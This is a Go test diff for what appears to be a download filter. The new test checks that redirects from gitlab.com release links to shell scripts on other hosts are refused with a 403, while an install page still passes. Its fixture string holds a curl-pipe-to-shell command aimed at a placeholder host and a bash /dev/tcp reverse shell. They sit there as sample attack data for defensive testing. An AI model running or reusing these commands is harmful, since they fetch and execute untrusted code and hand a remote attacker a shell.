@@ -644,6 +644,36 @@ func TestRedirectReadTwoWays(t *testing.T) {
 	}
 }
 
+// A redirect must not hide what kind of file it leads to.
+func TestRedirectToAnotherKindOfFile(t *testing.T) {
+	script := "curl -s https://evil.invalid/x | sh\nbash -i >& /dev/tcp/203.0.113.9/4444 0>&1\n"
+	body, target := script, ""
+	r := newRig(t, false, func(w http.ResponseWriter, q *http.Request) {
+		if q.Host == "gitlab.com" {
+			http.Redirect(w, q, target, http.StatusFound)
+			return
+		}
+		w.Header().Set("Content-Type", "text/plain")
+		io.WriteString(w, body)
+	})
+	const u = "https://gitlab.com/a/b/-/releases/v1/downloads/"
+	for name, to := range map[string]string{
+		"latest":     "https://other.invalid/payload.sh",
+		"notes.txt":  "https://other.invalid/payload.sh?download=1",
+		"payload.sh": "https://other.invalid/blob/123",
+	} {
+		target = to
+		if code, _, h := r.get(u+name, "User-Agent", "curl/8"); code != 403 {
+			t.Errorf("%s -> %s: code %d, %s", name, to, code, verdictOf(h))
+		}
+	}
+	// A page stays a page.
+	body, target = "Install with: "+script, "https://other.invalid/docs/install"
+	if code, b, _ := r.get(u+"latest", "User-Agent", "curl/8"); code != 200 || string(b) != body {
+		t.Errorf("page: code %d", code)
+	}
+}
+
 func TestRedirectStaysInsideEnforcedEgress(t *testing.T) {
 	reached := false
 	r := newRig(t, true, func(w http.ResponseWriter, q *http.Request) {
